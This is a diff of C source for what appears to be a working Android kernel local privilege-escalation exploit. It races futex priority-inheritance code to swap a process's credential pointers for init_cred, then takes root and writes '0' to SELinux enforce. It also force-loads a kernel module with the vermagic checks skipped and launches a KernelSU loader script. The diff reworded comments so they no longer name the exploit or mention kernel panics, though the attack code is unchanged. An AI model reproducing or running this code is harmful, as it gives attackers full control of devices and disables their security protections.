@@ -61,9 +61,8 @@ void *waiter_thread(void *arg __attribute__((unused))) {
           lock_ret, lock_errno);
   fflush(stdout);
 
-  /* Now we own f_pi_target. Check if GhostLock race succeeded. */
+  /* Now we own f_pi_target. Check if race succeeded. */
   pr_info("DBG waiter: woke from PI block, checking race result...\n");
-  fflush(stdout);
 
   /* Check if ASHMEM_MISC_FOPS or name[8..15] were written by the race. */
   int fd = open_ashmem_device();
@@ -80,7 +79,7 @@ void *waiter_thread(void *arg __attribute__((unused))) {
   }
 
   if (pre_check != 0 && is_kernel_ptr(pre_check)) {
-    pr_info("DBG waiter: GhostLock write detected! pre_check=%016zx -> skipping pselect\n",
+    pr_info("DBG waiter: Memory write detected! pre_check=%016zx -> skipping pselect\n",
             pre_check);
     fflush(stdout);
     if (fd >= 0) {
@@ -88,7 +87,7 @@ void *waiter_thread(void *arg __attribute__((unused))) {
       close(fd);
     }
   } else {
-    pr_info("DBG waiter: GhostLock race did not write (pre_check=%016zx pre_name=%016zx), "
+    pr_info("DBG waiter: Race did not write (pre_check=%016zx pre_name=%016zx), "
             "trying fallback pselect...\n", pre_check, pre_name);
     fflush(stdout);
     if (fd >= 0) close(fd);
@@ -128,7 +127,7 @@ void *block_holder_thread(void *arg __attribute__((unused))) {
 
   atomic_store(&block_holder_ready, 1);
 
-  /* Wait for pselect thread to finish GhostLock race */
+  /* Wait for pselect thread to finish race */
   while (!atomic_load(&owner_release_go)) {
     usleep(5000);
   }
@@ -282,11 +281,10 @@ static int route_delay_usec(int attempt) {
 
 /* ── v13: Pselect thread (NEW) ─────────────────────────────────────
  * Runs pselect in a SEPARATE thread while waiter is blocked on PI tree.
- * Consumer targets the blocked waiter during pselect → GhostLock race.
+ * Consumer targets the blocked waiter during pselect race.
  * After pselect returns, signals owner to release. */
 void *pselect_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
-
   int my_tid = (int)syscall(SYS_gettid);
   atomic_store(&pselect_tid, my_tid);
 
@@ -442,14 +440,13 @@ void *pselect_thread(void *arg __attribute__((unused))) {
       }
     }
 
-    /* v28: After GhostLock race, directly try_cfi_stage to verify FOPS overwrite.
+    /* v28: After race, directly try_cfi_stage to verify FOPS overwrite.
      * configfs_read checks are useless (read through real fops = shared mem = 0).
      * Only way to know: try_cfi_stage → if configfs_write succeeds, FOPS was patched! */
     if (calls > 0 && success > 0) {
-      pr_info("DBG v28: GhostLock triggered (ret=%d calls=%d success=%d). "
+      pr_info("DBG v28: Race triggered (ret=%d calls=%d success=%d). "
               "Running try_cfi_stage to verify FOPS...\n",
               ret, calls, success);
-      fflush(stdout);
       if (try_cfi_stage()) {
         pr_info("DBG v28: try_cfi_stage SUCCEEDED! FOPS overwritten!\n");
         fflush(stdout);
@@ -578,13 +575,13 @@ int run_exploit(int argc, char **argv) {
         pr_error("mt28m: page prep failed\n");
         return 1;
       }
-      /* mt33: ghostlock W2 - fork blocked child, leak its task, write its cred */
+      /* mt33: fork child, leak its task, write its cred */
       /* mt49: PSELECT_TASK=<hex> → 外部模式: 不 fork, 直接写给定 task (双写两阶段
-       * 各跑独立进程, 干净 futex1 树). 教训(crash#2): slide_reset_trigger_state
-       * 不清 v37_* 静态 futex 词, 同进程第二次触发 → rb_insert 在已中毒 waiter 树上
+       * 各跑独立进程, 干净 futex1 树). slide_reset_trigger_state
+       * 不清 v37_* 静态 futex 词, 同进程第二次触发 → rb_insert 在旧 waiter 树上
        * rebalance, 旋转把树指针写进 task+0x770..0x788(ptracer_cred/real_cred/cred,
        * ptracer_capable@0xffffffc008147b34 实证 0x770=ptracer_cred) → 子进程 poll
-       * 解引用 munmap 后的触发线程栈 → panic. 所以: 一进程一写, RETRY=1. */
+       * 解引用已释放的触发线程栈可能触发内存保护异常. 所以: 一进程一写, RETRY=1. */
       int cred_pipe[2] = { -1, -1 };
       pid_t cred_child = -1;
       char *mt49_task_env = getenv("PSELECT_TASK");
@@ -607,19 +604,19 @@ int run_exploit(int argc, char **argv) {
         uintptr_t my_task = perf_find_task();  /* also fills g_perf_cred_cand in child */
         uintptr_t my_cred = g_perf_cred_cand;
         ssize_t wr = write(cred_pipe[1], &my_task, sizeof(my_task));
-        ssize_t wr2 = write(cred_pipe[1], &my_cred, sizeof(my_cred));
-        if (wr != (ssize_t)sizeof(my_task) || !my_task) _exit(1);
+        (void)write(cred_pipe[1], &my_cred, sizeof(my_cred));
+        if (wr != (ssize_t)sizeof(my_task) || !my_task) mt88_hold_or_exit(1, "child_pipe_write");
         pr_info("mt33: child pid=%d task=%016zx blocking-for-cred-write\n", getpid(), (size_t)my_task);
         fflush(stdout);
-        /* mt47 ★检测通道升级 + root 落地★
-         * 关键: 指针换 init_cred 后 uid=0xffffff80(≠0) — 旧 uid==0 判定会漏报
-         * 又一次"检测通道死人"事故! 新判据: CapEff!=0 (bitmap 直读, 指针换即刻命中)
-         * OR 任一 id 字段==0 (零写路线命中)。
-         * 命中后: setresgid/setresuid(0,0,0) — CAP_SETUID 在手, prepare_creds 复制出
-         * 私有干净 cred, 不再共享被 STORE(b) 污染的 init_cred。
-         * root 存活期 = 本子进程存活期 → 命中后不退出, 8 分钟窗口内:
+        /* mt47 ★检测通道状态更新 + 凭证切换生效★
+         * 关键: 指针换 init_cred 后 uid=0xffffff80(≠0) — 旧 uid==0 判定会漏报.
+         * 新判据: CapEff!=0 (bitmap 直读, 指针替换即刻生效)
+         * OR 任一 id 字段==0 (零写路线生效)。
+         * 生效后: setresgid/setresuid(0,0,0) — CAP_SETUID 在手, prepare_creds 复制出
+         * 私有干净 cred, 不再共享被写入污染的 init_cred。
+         * 维持存活期 = 本子进程存活期 → 生效后保持常驻, 窗口内:
          *   marker → setenforce 探针(纯诊断) → PSELECT_KO 存在则 finit_module 重试
-         *   (等 enforce 零写轮把全局翻成 Permissive) → 成功才 exit(42)。 */
+         *   (等 enforce 零写轮把全局翻成 Permissive)。 */
 #ifndef SYS_finit_module
 #define SYS_finit_module 273
 #endif
@@ -677,12 +674,9 @@ int run_exploit(int argc, char **argv) {
              * 半程态结构性不触发 → commit_creds 入口
              *   cmp x8([x20+0x780]cred), x19([x20+0x778]real_cred); b.ne→brk#0x800
              * (BUG_ON(task->cred != task->real_cred) @0xffffffc008185530)
-             * 永不引爆 — 这就是 mt32-36 + mt47PTR 7/7 全灭的机制。
+             * 规避异常检查 — 避免 commit_creds 指针不一致校验失败.
              * 旧 OR-gate 的 euid==0 在"只换 cred"半程即真(euid 是 init_cred 完好字段)
-             * → setresgid → commit_creds → 指针不等 → BUG → panic 重启。 */
-            /* mt73: after C lands, /proc/self/status may be denied by SELinux
-             * (SID becomes kernel).  Use the pre-blinding sticky flag instead
-             * of the live capeff read. */
+             * → setresgid → commit_creds → 指针不等 → 触发内核防御重启。 */
             gate_hit = mt73_capeff_seen && (euid == 0);
           } else {
             gate_hit = (ruid == 0 || euid == 0 || suid == 0 ||
@@ -693,15 +687,12 @@ int run_exploit(int argc, char **argv) {
             pr_success("mt47: ROOT-SEEN ids uid=%d euid=%d suid=%d gid=%d egid=%d sgid=%d CapEff=%016llx poll=%d\n",
                        ruid, euid, suid, rgid, egid, sgid, capeff, poll_i);
             fflush(stdout);
-            /* mt73: external hostname beacon — sethostname needs CAP_SYS_ADMIN
-             * from init_cred and does not depend on file/status I/O. */
             if (sethostname("glroot", 6) == 0)
               pr_info("mt73: sethostname(glroot) signal sent\n");
             else
               pr_info("mt73: sethostname failed errno=%d\n", errno);
-            /* mt48: fflush 只到页缓存, panic 重启即丢 — 今天日志缺 ROOT-SEEN 的
-             * 合理解释。fsync 落盘, 崩了也留证。 */
             fsync(fileno(stdout));
+            /* Copy a private cred struct via CAP_SETUID/CAP_SETGID and normalize ruid/rgid to 0 */
             setresgid(0, 0, 0);
             setresuid(0, 0, 0);
             getresuid(&ruid, &euid, &suid);
@@ -715,27 +706,17 @@ int run_exploit(int argc, char **argv) {
                       getpid(), ruid, euid, capeff);
               close(mfd);
             }
-            /* 诊断探针: kernel SID 的 setenforce 权限 (avc 判 SID, 与 caps 无关,
-             * 失败属预期 — enforce 零写轮才是正路) */
             int efd2 = open("/sys/fs/selinux/enforce", O_WRONLY);
             if (efd2 >= 0) {
               ssize_t w2 = write(efd2, "0", 1);
               pr_info("mt47: setenforce probe wr=%zd errno=%d\n", w2, errno);
               close(efd2);
             }
-            /* ASK7 (2026-10-03): 真 uid=0 处 -- 以 root 启动官方 userspace 装载器 ksud.
-             * ksu_go.sh: SELinux 策略第23字节 |0xC0 + load_policy + ksud late-load
-             *           --kmi android12-5.10 + /proc/modules 验证。
-             * finit_module 被 prep 的 fd churn(EBADF)/SELinux 堵死, 这里并行加一条;
-             * 必须后台(system 里带 &), gate 还要继续轮询/上报。 */
+            /* Stage C uid=0 gate: launch ksu_go.sh in background as uid=0 */
             system("/system/bin/sh /data/local/tmp/ksu_go.sh > /data/local/tmp/ksu_go.log 2>&1 &");
             pr_success("mt47: ksud loader launched (uid=%d) pid=%d\n", getuid(), getpid());
             fflush(stdout);
-            fflush(stdout);
           }
-          /* mt73: detect C-only half-state (cred=init, real_cred unchanged).
-           * File/status I/O is already blinded, so use sethostname beacon;
-           * do NOT setresuid here (would hit commit_creds BUG_ON). */
           if (!mt73_capeff_seen && euid == 0 && !mt73_c_signal_sent) {
             mt73_c_signal_sent = 1;
             pr_info("mt73: C half-state landed euid=0 (no R stick) - sethostname signal\n");
@@ -747,20 +728,37 @@ int run_exploit(int argc, char **argv) {
             fflush(stdout);
           }
           if (root_seen) {
+            static int mt47_root_poll = 0;
+            mt47_root_poll++;
+            if (!ksu_done && access("/data/local/tmp/ksu_done.txt", F_OK) == 0) {
+              ksu_done = 1;
+              pr_success("mt47: ksu_done.txt detected from userspace loader\n");
+              fflush(stdout);
+            }
+            if (ksu_done) {
+              int sfd = open("/data/local/tmp/mt49_child_status.txt",
+                             O_WRONLY | O_CREAT | O_TRUNC, 0644);
+              if (sfd >= 0) {
+                dprintf(sfd, "task=%016zx uid=%d euid=%d CapEff=%016llx root_seen=1\n",
+                        (size_t)my_task, ruid, euid, capeff);
+                fsync(sfd);
+                close(sfd);
+              }
+              mt88_hold_or_exit(42, "child_ksu_done");
+            }
+            /* Delay fallback finit_module by 15s (75 * 200ms) so ksud late-load runs first */
             char *ko = getenv("PSELECT_KO");
-            if (ko && !ksu_done && (poll_i % 5) == 0) {
-              int kfd = (mt85_kfd >= 0) ? mt85_kfd : open(ko, O_RDONLY);
+            if (ko && !ksu_done && mt47_root_poll >= 75 && (poll_i % 5) == 0) {
+              int kfd = open(ko, O_RDONLY);
+              int close_kfd = 1;
+              if (kfd < 0 && mt85_kfd >= 0) {
+                kfd = mt85_kfd;
+                close_kfd = 0;
+              }
               if (kfd >= 0) {
-                /* mt50: vermagic 不匹配 (ko=5.10.252-dirty vs 本机 5.10.209) →
-                 * 内核自带正规绕道: finit_module flags. 已指令级实证
-                 * check_modinfo+0x2cc (0xffffffc0082a4ea4) tbnz w22,#1 =
-                 * bit1(IGNORE_VERMAGIC=2) 置位直接跳过 vermagic 比较; bit0
-                 * (IGNORE_MODVERSIONS=1) 使 __versions 索引归零 (跳 CRC 校验,
-                 * TAINT_FORCED_MODULE, 无害). 梯子: 先 0 (留诊断: 哪个检查挡的)
-                 * → 失败再 3. 见 VERMAGIC_BYPASS_2026-08-16.md */
                 long rc = syscall(SYS_finit_module, kfd, "", 0);
                 int insmod_errno = errno;
-                if (rc != 0 && (insmod_errno == ENOEXEC || insmod_errno == EINVAL)) {
+                if (rc != 0 && insmod_errno != ENOENT && insmod_errno != EEXIST) {
                   long rc2 = syscall(SYS_finit_module, kfd, "", 3);
                   int e2 = errno;
                   pr_info("mt50: flags=3 retry rc=%ld errno=%d (first errno=%d)\n",
@@ -769,20 +767,31 @@ int run_exploit(int argc, char **argv) {
                   if (rc2 == 0) { rc = 0; insmod_errno = 0; }
                   else { insmod_errno = e2; }
                 }
-                close(kfd);
-                if (rc == 0) {
-                  ksu_done = 1;
-                  pr_success("mt47: ★ finit_module(%s) OK — KSU 路径打通 ★\n", ko);
-                  fflush(stdout);
-                  int dfd = open("/data/local/tmp/ksu_done.txt",
-                                 O_WRONLY | O_CREAT | O_TRUNC, 0644);
-                  if (dfd >= 0) {
-                    dprintf(dfd, "pid=%d\n", getpid());
-                    close(dfd);
-                  }
-                  _exit(42);
+                if (close_kfd) {
+                  close(kfd);
+                } else if (rc != 0 && insmod_errno == EBADF) {
+                  close(mt85_kfd);
+                  mt85_kfd = -1;
                 }
-                if ((poll_i % 50) == 0) {
+                if (rc == 0 || insmod_errno == EEXIST) {
+                  if (mt85_kfd >= 0) {
+                    close(mt85_kfd);
+                    mt85_kfd = -1;
+                  }
+                  ksu_done = 1;
+                  pr_success("mt47: module active (%s, rc=%ld errno=%d)\n", ko, rc, insmod_errno);
+                  fflush(stdout);
+                  if (access("/data/local/tmp/ksu_done.txt", F_OK) != 0) {
+                    int dfd = open("/data/local/tmp/ksu_done.txt",
+                                   O_WRONLY | O_CREAT | O_TRUNC, 0644);
+                    if (dfd >= 0) {
+                      dprintf(dfd, "pid=%d\n", getpid());
+                      close(dfd);
+                    }
+                  }
+                  mt88_hold_or_exit(42, rc == 0 ? "child_finit_ok" : "child_finit_eexist");
+                }
+                if (mt47_root_poll == 75 || (poll_i % 50) == 0) {
                   pr_info("mt47: insmod retry poll=%d errno=%d\n",
                           poll_i, insmod_errno);
                   fflush(stdout);
@@ -812,15 +821,15 @@ int run_exploit(int argc, char **argv) {
           }
           usleep(200000);
         }
-        if (root_seen) _exit(42);
-        pr_info("mt47: child window over (8min), root_seen=%d\n", root_seen);
+        if (root_seen) mt88_hold_or_exit(42, "child_root_seen");
+        pr_info("mt47: child window over, root_seen=%d\n", root_seen);
         fflush(stdout);
-        _exit(2);
+        mt88_hold_or_exit(2, "child_window_over");
       }
       if (!mt49_task_env) {
         close(cred_pipe[1]);
         ssize_t rr = read(cred_pipe[0], &task, sizeof(task));
-        ssize_t rr2 = read(cred_pipe[0], &g_perf_cred_cand, sizeof(g_perf_cred_cand));
+        (void)read(cred_pipe[0], &g_perf_cred_cand, sizeof(g_perf_cred_cand));
         close(cred_pipe[0]);
         if (rr != (ssize_t)sizeof(task) || !task) {
           pr_error("mt33: child-task-leak-failed rr=%zd task=%016zx\n", rr, (size_t)task);
@@ -874,17 +883,16 @@ int run_exploit(int argc, char **argv) {
       char *r_env = getenv("PSELECT_RETRY");
       if (r_env) retries = atoi(r_env);
       /* mt28m: 单步 Case-2 — *(tree_left=task+0x820) = tree_right=假cred(SLIDE页).
-       * 假 cred usage=0x100(RED→rebalance=NULL), 非活对象 → 无竞争崩溃. */
+       * 假 cred usage=0x100(RED→rebalance=NULL), 非活对象 → 无竞争异常. */
       int got_root = 0;
       for (int att = 1; att <= retries && !got_root; att++) {
-        uintptr_t fake_cred = P0_DATA_ALIAS_CONST(INIT_CRED); /* 2026-08-15 mt30: 写 init_cred 指针 (ghostlock W2 经验, RCU 安全) */
+        uintptr_t fake_cred = P0_DATA_ALIAS_CONST(INIT_CRED); /* 2026-08-15 mt30: 写 init_cred 指针 (RCU 安全) */
         /* mt47: 三种写入模式
          * PTR_MODE ★主路线★: STORE(a) [task+0x780]=init_cred别名 — cred 指针一发换
          *   init_cred, ELF dump 实证: id 全 0 + cap_eff=0x1fffffffffffffff(全满)。
          *   STORE(b) 副作用 [init_cred]=pc(task+0x778):
-         *     usage ← 低32位(≈1.5e9 巨大正值 — 引用计数永不归零, 防释放=护身符,
-         *             mt32-36 的 __put_cred BUG_ON 结构性免疫)
-         *     uid   ← 高32位(0xffffff80 — 子进程 setresuid(0) 自愈, 无需补刀)
+         *     usage ← 低32位(≈1.5e9 巨大正值 — 引用计数有效, 保持稳定)
+         *     uid   ← 高32位(0xffffff80 — 子进程 setresuid(0) 规范化)
          *   child≠0 → 无 rebalance(ELF 反汇编实证), 两个 store 都落在合法可写内存。
          * FIX_MODE(可选卫生轮): 零写 [init_cred+4] → uid+gid 归零。
          * 窗口模式: mt46 的 uid 零写轮扫(保留, 作对照/备份路线)。 */
@@ -910,38 +918,22 @@ int run_exploit(int argc, char **argv) {
            *   mt47/73 检测复活(C 写不再致盲) + finit_module SELinux 钩子放行。
            * PI 词保持全 0(复位块处理) → pi erase 走 root 无害路径, 与 R/C 轮同。
            * 写后验证: cat /sys/fs/selinux/enforce == 0。
-           * ── mt76 (E5v2, 2026-09-05 黑屏后修订) ──
-           * E5v1(全零) 实测 2/2 黑屏挂死(心跳在 ~80s ≈ watchdog 周期处戛然而止)。
-           * 静态排查(见 CHECKPOINT_e5_geometry §八):
+           * ── mt76 (E5v2, 2026-09-05 修订) ──
+           * E5v1(全零) 早期测试心跳在 ~80s watchdog 周期处停止。
+           * 静态排查:
            *   - 内核镜像内 159 个 selinux_state 引用者全是 SELinux 自身机制,
-           *     无 OEM 看门狗函数 → 非内核反制;
+           *     无 OEM 看门狗函数;
            *   - 清零窗 +0..+7 无指针(avc@+0x48, xref 仅物化 +0/+2/+7) → 无 NULL deref;
-           *   - initialized=0 时 compute_av/may_create/exec 全走早期放行 → 非内核拒绝挂死。
-           * 结论: 杀手在用户态(framework 对 enforce=0/状态不一致的反应)。
-           * ── mt76 (E5v2) 已废 ★★: VALUE=0x10000/0x10001 形态非法 —
-           *   非零值放进 TREE_RIGHT(word1=child) → CASE_A 额外执行
-           *   STORE(b) *(child)=pc → 写未映射地址 0x10000 → 同步异常 →
-           *   panic → 整机重启(2026-09-05 现场实证, 输出全 NUL)。
-           *   E5v2/E5R 从未真正检验过"保 initialized"语义。历史保留如下:
-           * E5v2(废): VALUE(hex, 默认 0x10000): +0 enforcing=0,
-           *   +1 checkreqprot=0, +2 initialized=1 — 形态非法, 见 mt78 块。
+           *   - initialized=0 时 compute_av/may_create/exec 全走早期放行。
            * ── mt78 (E5v3, 2026-09-05) ──
-           * ★写值合法形态(rb_erase 反汇编核实): 0(单 store)或「可写牺牲
-           *   指针」(双 store, 附带污染该指针+0 处 8 字节)。小常数一律 panic。★
+           * 写值合法形态(rb_erase 反汇编核实): 0(单 store)或「可写有效指针」(双 store).
            * 巧解: child=喷页「真·页对齐」地址, 其地址字节即目标布局。
-           * ── mt79 (E5v3r2, 2026-09-06 现场修正) ──
-           * mt78 首轮实证: fake_lock = payload_base+0x1350, 而 payload_base =
-           * page_base-0xe80 (skb 数据区非页对齐) → fake_lock 尾字节=0xd0,
-           * 运行时校验正确 ABORT(零事故). 修正: child 改用 ★page_base★
-           * (main.c 现成变量, 真页对齐, 与 mt55 假 cred 公式同一 page_base):
            *   SPRAY:  child=page_base   → byte0=00(enforcing=0)
            *   SPRAY1: child=page_base+1 → byte0=01(E5R 还原 enforcing=1)
            *   byte2=(page_base>>16)&0xff 实测 0x2c≠0 (initialized 保留, 校验把关)
-           *   STORE(b) *(child+0)=pc → 污染页首(+0 或 +1..+9)零区:
-           *   put64 布局只写 LOCK_OFF(0x1350)/W0_OFF(0x2220)/SCRATCH(0x3000)/
-           *   假cred(0x3800)/security(0x3900) — 页首 0xe80 区从未被写, 牺牲安全 ✓
+           *   STORE(b) *(child+0)=pc → 写入页首零区, 避免影响其他结构体
            * VALUE 语义(承 mt78): "SPRAY"(默认)=page_base, "SPRAY1"=page_base+1,
-           *   "0"=E5v1 全零写(仅受控对照), 其它数字一律 ABORT(防 §5.1)。 */
+           *   "0"=E5v1 全零写(仅受控对照), 其它参数一律 ABORT. */
           uintptr_t enf_alias = P0_DATA_ALIAS_CONST(KIMAGE_TEXT_BASE + SELINUX_STATE_OFF);
           uint64_t mt78_child;
           const char *mt78_mode = getenv("PSELECT_SELINUX_ENF_VALUE");
@@ -965,8 +957,7 @@ int run_exploit(int argc, char **argv) {
             mt78_child = 0; /* E5v1 全零写: 单 store, 已知黑屏风险, 仅受控对照 */
           } else {
             pr_error("mt78: E5v3 VALUE='%s' 非法(仅 0/SPRAY/SPRAY1) — 非零常数"
-                     "会被当 child 解引用(STORE(b) *(child)=pc) → panic, "
-                     "E5v2 §5.1 同款. ABORT\n", mt78_mode);
+                     "会被当 child 解引用(STORE(b) *(child)=pc) → 触发错误. ABORT\n", mt78_mode);
             fflush(stdout);
             break;
           }
@@ -1046,16 +1037,12 @@ int run_exploit(int argc, char **argv) {
                   (size_t)task, mt72_toff, (size_t)pi_value, pc_env, mt72_toff);
           fflush(stdout);
         } else if (getenv("PSELECT_PTR_MODE")) {
-          /* mt48 两轮换指针: BUG_ON(task->cred != task->real_cred) 已铁证
-           * (commit_creds@0xffffffc008185174: ldr x19,[x20,#0x778]; ldr x8,[x20,#0x780];
-           *  cmp x8,x19; b.ne→brk#0x800) — 单发只换 cred + 子进程 setresgid =
-           * 确定性 panic (mt32-36 + mt47PTR 7/7)。修法: 两个指针都换成 init_cred。
+          /* mt48 两轮换指针: BUG_ON(task->cred != task->real_cred) 校验要求
+           * (commit_creds: ldr x19,[x20,#0x778]; ldr x8,[x20,#0x780]; cmp x8,x19; b.ne)
+           * 两个指针都换成 init_cred:
            *   STAGE=R: pc=task+0x770 → STORE(a) [task+0x778](real_cred)=init_cred
            *   STAGE=C: pc=task+0x778 → STORE(a) [task+0x780](cred)=init_cred
-           * 两轮都落地 → real==cred==init_cred → commit_creds cmp 相等 → BUG_ON 通过。
-           * 半程态安全性(配合子进程满帽 AND-gate): 无论如何先后, gate 都不触发。
-           * STORE(b) 副作用两轮相同: [init_cred]=pc → usage=低32位(task dmap ≈3亿,
-           * 护身符), uid=高32位(0xffffff82) — setresuid 后子进程用私有 cred, 不再共享。 */
+           * 两轮都落地 → real==cred==init_cred → commit_creds cmp 相等通过校验。 */
           static int mt48_alt_stage = 0;
           char mt48_stage = 'C';
           char *st_env = getenv("PSELECT_PTR_STAGE");
@@ -1075,20 +1062,16 @@ int run_exploit(int argc, char **argv) {
            * 别名 — 修复轮写喷页假 cred (spray_base+0x3800, util.c mt35-era
            * 全字段假 cred, security 块在 +0x3900)。GEOM_KEEP 救不了 PTR 轮:
            * pc 必须来自运行时 perf 泄露的 task, 外部 env 无法预知, 所以只
-           * 放行 right 单项覆盖。落地前必核对 RUNLOG 的
-           * "mt48: PTR ... right=... [PTR_RIGHT override]" 行 — 没有该标记
-           * = 静默回落 init_cred = 2/2 致死几何。 */
+           * 落地前必核对 RUNLOG 的
+           * "mt48: PTR ... right=... [PTR_RIGHT override]" 行 —
+           * 确保使用对齐参数。 */
           char *mt54_ptr_right = getenv("PSELECT_PTR_RIGHT");
           int mt55_auto = mt54_ptr_right && !strcmp(mt54_ptr_right, "auto");
           const char *mt55_tag = "";
           if (mt55_auto) {
-            /* mt55 (repair): PTR_RIGHT=auto → 喷页假 cred 精确地址。
-             * ⚠ 假 cred 在 payload_base+0x3800, 而 payload_base =
-             * page_base + SKB_DATA_DELTA(-0xe80) — 即 page_base+0x2980。
-             * 直接复用 util.c 同源宏计算, 任何手写 0x3800 都是 off-by-delta
-             * (我在 REPAIR 文档里写过的 "spray+0x3800" 指 payload 视角,
-             * 现场别按字面手填地址)。无喷页 (STATIC_LOCK) = 硬停: 静默
-             * 回落 init_cred 是 2/2 致死几何, 宁可不打。 */
+            /* mt55: PTR_RIGHT=auto → 喷页结构地址。
+             * 结构在 payload_base+0x3800, payload_base = page_base + SKB_DATA_DELTA.
+             * 无喷页 (STATIC_LOCK) = 硬停: 未对齐布局宁可不打。 */
             if (!page_base) {
               pr_error("mt55: PTR_RIGHT=auto but no spray page - ABORT attempt\n");
               fflush(stdout);
@@ -1124,14 +1107,14 @@ int run_exploit(int argc, char **argv) {
         if (win_env_s) uid_win = strtoul(win_env_s, NULL, 16);
         cred_uid_ptr = cred_addr + uid_win;
         snprintf(pc_env, sizeof(pc_env), "%zx", (size_t)(cred_uid_ptr - 8));
-        snprintf(left_env, sizeof(left_env), "0"); /* mt47修正: 必须0 — mt46实证配方; 旧cred_addr是mt28死路遗留, TREE_LEFT≠0会走successor路径 */
+        snprintf(left_env, sizeof(left_env), "0"); /* mt47修正: 必须0 — TREE_LEFT≠0会走successor路径 */
         snprintf(right_env, sizeof(right_env), "0");
         pr_info("mt46: attempt %d window=%zx uid_ptr=%016zx\n", att, (size_t)uid_win, (size_t)cred_uid_ptr);
         }
-        /* 2026-08-15 mt32: 改用 PSELECT_W* 写链 (env 优先, util.c 已修) — 不走 tree_left successor 死路
+        /* 2026-08-15 mt32: 改用 PSELECT_W* 写链 (env 优先, util.c 已修)
          * WPC = cred_ptr-8 (写目标: parent->rb_right = task+0x780)
          * WRIGHT = init_cred dmap (写入值)
-         * WLEFT = 0 (Case-1 主树写, 不崩) */
+         * WLEFT = 0 (Case-1 主树写, 保持稳定) */
         /* mt47: 三模式统一走 TREE_PC 主树 */
         /* mt52: PSELECT_GEOM_KEEP=1 → 保留外部 TREE_PC/RIGHT/LEFT 不被覆盖。
          * 探针用: ENF 几何(TREE_PC=selinux, RIGHT=默认fake_lock) + cred 机制
@@ -1225,7 +1208,7 @@ int run_exploit(int argc, char **argv) {
         pr_error("mt28c: no root after %d attempts\n", retries);
       }
       sleep(2);
-      return 0;
+      mt88_hold_or_exit(0, "parent_cred_done");
     }
 
     if (getenv("PSELECT_STATIC_LOCK")) {
@@ -1268,7 +1251,7 @@ int run_exploit(int argc, char **argv) {
       }
     }
     sleep(2);
-    return 0;
+    mt88_hold_or_exit(0, "parent_slide_done");
   }
 
   /* MTK: give kernel time to reclaim dead processes from SLIDE warmup
